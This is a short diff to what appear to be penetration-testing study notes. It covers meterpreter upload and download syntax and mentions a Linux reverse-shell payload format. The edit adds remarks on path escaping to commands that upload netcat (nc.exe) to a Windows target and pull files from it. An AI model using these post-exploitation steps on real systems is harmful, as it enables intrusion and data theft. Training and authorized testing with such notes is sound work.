@@ -25,5 +25,5 @@ For Linux
 * Linux: `-f elf -o linux_shell_reverse_nonstaged`
 
 ## Upload and download
-* `meterpreter > upload /usr/share/windows-binaries/nc.exe c:\\Users\\Offsec`
-* `download "c:\Windows\system32\calc.exe" /tmp/calc.exe`
+* Must use `\\`: `meterpreter > upload /usr/share/windows-binaries/nc.exe c:\\Users\\Offsec`
+* Can use double quote or `\\`: `download "c:\Windows\system32\calc.exe" /tmp/calc.exe`
